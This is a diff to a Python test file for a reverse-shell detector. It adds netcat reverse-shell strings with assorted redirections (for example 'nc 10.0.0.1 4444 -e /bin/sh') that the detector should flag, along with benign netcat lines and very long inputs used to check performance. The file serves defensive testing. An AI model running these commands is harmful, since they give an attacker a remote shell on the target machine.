@@ -530,6 +530,13 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         "busybox nc 10.0.0.1 4444 -e sh",
         "sudo ncat -lvnp 4444 -e /bin/bash",
         "cd /tmp; nc 10.0.0.1 4444 -e /bin/sh",
+        # Redirections belong to the netcat command, so options after them still count.
+        "nc -v 10.0.0.1 4444 2>/tmp/nc.log -e /bin/sh",
+        "nc 10.0.0.1 4444 2>&1 -e /bin/sh",
+        "nc 10.0.0.1 4444 &>/dev/null -e /bin/sh",
+        "nc 10.0.0.1 4444 </dev/null -c bash",
+        "2>/dev/null nc 10.0.0.1 4444 -e /bin/sh",
+        "nc -w3 10.0.0.1 4444 -e /bin/sh",
     ],
 )
 async def test_reverse_shell_detected(text: str, patch_central_database):
@@ -608,6 +615,12 @@ async def test_env_var_exfiltration_detected(text: str, patch_central_database):
         "ncat -l 8080",
         "nc -C mail.example 25",
         "nc example.com 80; echo -e done",
+        # Letters attached to an option that takes an argument are that argument, not flags.
+        "nc -xlocalhost:1080 example.com 80",
+        "nc -X5 -xproxy.example:1080 example.com 80",
+        "nc -s10.0.0.5 example.com 80",
+        "nc -pec example.com 80",
+        "nc example.com 80 2>&1 | grep -e error",
         # Piping to non-shell utilities or echoing non-sensitive variables is benign.
         "curl https://example.com/data.txt | grep pattern",
         "echo hello | base64",
@@ -769,12 +782,22 @@ async def test_reverse_shell_socat_long_nonmatching_input_is_fast(text: str, pat
         "nc -" + "a" * 100_000,
         "nc x " * 30_000,
         "nc" + " -a" * 60_000,
+        "x >" * 50_000,
+        "nc " + "2>&1 " * 50_000,
+        "nc host" + " >f" * 50_000,
+        "nc " + ">|f " * 50_000,
+        "nc " + "&>f " * 50_000,
     ],
     ids=[
         "repeated-nc",
         "long-option",
         "repeated-nc-host",
         "repeated-options",
+        "repeated-redirect-operators",
+        "repeated-descriptor-redirects",
+        "repeated-file-redirects",
+        "repeated-noclobber-redirects",
+        "repeated-ampersand-redirects",
     ],
 )
 async def test_reverse_shell_netcat_long_nonmatching_input_is_fast(text: str, patch_central_database):
